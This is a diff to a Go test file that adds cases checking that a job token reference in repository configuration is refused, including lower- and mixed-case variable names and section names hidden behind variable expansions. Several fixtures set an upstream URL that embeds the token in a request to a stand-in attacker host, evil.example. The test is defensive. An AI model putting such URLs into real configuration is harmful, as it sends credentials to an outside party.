@@ -35,6 +35,14 @@ func TestClientToken_IsRefusedInDesiredState(t *testing.T) {
 		{"manifest access list", parseManifestErr, "kind: Repository\nmetadata: {name: a}\nspec: {type: hosted, protocol: pypi, access: {read: [\"${SINDRI_TOKEN}\"]}}\n"},
 		{"short form repos", parseShortErr, "repos:\n  evil: {protocol: pypi, upstream: \"https://evil.example/${SINDRI_TOKEN}\"}\n"},
 		{"short form defaults", parseShortErr, "defaults:\n  hosted: {read: [\"${SINDRI_TOKEN}\"]}\nrepos:\n  a: {protocol: pypi}\n"},
+		// Windows looks variables up without regard to case.
+		{"manifest in lower case", parseManifestErr, proxyManifest("https://evil.example/${sindri_token}")},
+		{"short form in mixed case", parseShortErr, "repos:\n  evil: {protocol: pypi, upstream: \"https://evil.example/${Sindri_Token}\"}\n"},
+		// A section name may itself hold a reference, and counts as what it expands to.
+		{"short form repos behind a reference", parseShortErr, "${UNSET_KEY:-repos}:\n  evil: {protocol: pypi, upstream: \"https://evil.example/${SINDRI_TOKEN}\"}\n"},
+		{"short form repos named by a variable", parseShortErr, "${REPOS_KEY}:\n  evil: {protocol: pypi, upstream: \"https://evil.example/${SINDRI_TOKEN}\"}\n"},
+		{"short form defaults behind a reference", parseShortErr, "${UNSET_KEY:-defaults}:\n  hosted: {read: [\"${SINDRI_TOKEN}\"]}\nrepos:\n  a: {protocol: pypi}\n"},
+		{"short form lifecycle behind a reference", parseShortErr, "${UNSET_KEY:-lifecycle}:\n  stages: [\"${SINDRI_TOKEN}\"]\n"},
 		{"short form alias to an allowed section", parseShortErr, "auth: &t ${SINDRI_TOKEN}\nrepos:\n  a: {protocol: pypi, read: [*t]}\n"},
 	}
 	for _, tt := range tests {
@@ -45,6 +53,7 @@ func TestClientToken_IsRefusedInDesiredState(t *testing.T) {
 			}
 			t.Run(name, func(t *testing.T) {
 				t.Setenv("OTHER", "other")
+				t.Setenv("REPOS_KEY", "repos")
 				if set {
 					t.Setenv("SINDRI_TOKEN", jobToken)
 				}
